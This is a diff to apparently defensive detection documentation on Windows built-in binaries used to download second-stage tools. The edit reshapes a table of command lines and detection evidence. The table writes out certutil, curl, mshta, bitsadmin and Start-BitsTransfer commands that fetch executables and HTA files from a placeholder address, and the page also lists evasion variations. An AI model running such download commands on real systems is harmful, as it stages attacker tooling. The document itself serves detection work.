@@ -15,13 +15,13 @@ attack: ["T1105", "T1197", "T1218.005"]
 
 Once an operator has a shell, the next step is usually to fetch a second-stage tool, and doing it with a binary Windows already ships keeps them off the "new executable" alerts. Each of these tools shows you a different amount. `certutil` and `curl` make the connection themselves, `mshta` fetches and runs an HTA in one go, and `bitsadmin` or PowerShell's `Start-BitsTransfer` only queue a job that the BITS service runs later from `svchost.exe`.
 
-| Tool | Typical command | Process that connects | Best evidence |
-| --- | --- | --- | --- |
-| `certutil.exe` | `certutil -urlcache -f http://203.0.113.9/a.exe a.exe` | `certutil.exe` | Sysmon 3, plus the [windash](/docs/deeper/windash) command-line rule |
-| `curl.exe` | `curl -o a.dll http://203.0.113.9/a.dll` | `curl.exe` | Sysmon 3 |
-| `mshta.exe` | `mshta http://203.0.113.9/x.hta` | `mshta.exe` | Sysmon 3 |
-| `bitsadmin.exe` | `bitsadmin /transfer j /download http://203.0.113.9/a.exe C:\Users\Public\a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 with `RemoteName` |
-| PowerShell | `Start-BitsTransfer -Source http://203.0.113.9/a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 |
+| Typical command | Process that connects | Best evidence |
+| --- | --- | --- |
+| `certutil -urlcache -f http://203.0.113.9/a.exe a.exe` | `certutil.exe` | Sysmon 3, plus the [windash](/docs/deeper/windash) command-line rule |
+| `curl -o a.dll http://203.0.113.9/a.dll` | `curl.exe` | Sysmon 3 |
+| `mshta http://203.0.113.9/x.hta` | `mshta.exe` | Sysmon 3 |
+| `bitsadmin /transfer j http://203.0.113.9/a.exe C:\Users\Public\a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 with `RemoteName` |
+| `Start-BitsTransfer -Source http://203.0.113.9/a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 |
 
 The operator writes the command line, so every rule you write on it is a rule they can study and step around. The operating system makes the connection on their behalf, and the process name on it is much harder to change.
 
@@ -121,7 +121,7 @@ Sysmon's network events do not carry `ParentImage` themselves, so the filter onl
 | Variation | Effect | What still catches it |
 | --- | --- | --- |
 | Pass the URL through a curl config file, an environment variable or split strings | Command-line rules miss it | The connection rule |
-| Copy `certutil.exe` to `C:\Users\Public\cu.exe` | `Image|endswith` misses it in both rules | Add `OriginalFileName` to the process rule, and see [renamed binaries](/docs/deeper/renamed) |
+| Copy `certutil.exe` to `C:\Users\Public\cu.exe` | An `endswith` match on `Image` misses it in both rules | Add `OriginalFileName` to the process rule, and see [renamed binaries](/docs/deeper/renamed) |
 | Use BITS through PowerShell instead of `bitsadmin` | The download comes from `svchost.exe` | BITS-Client event 16403, as in [BITS Transfer Job Download From Direct IP](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/bits_client/win_bits_client_new_transfer_via_ip_address.yml) |
 | Fetch from an internal file share the operator already controls | The private-range filter hides it | Lateral movement rules, and SMB from workstations to workstations |
 | Use a domain fronted through a CDN | The connection looks like any HTTPS to a CDN | Only the process name, so the rule still fires, but analysts must not dismiss CDN addresses |
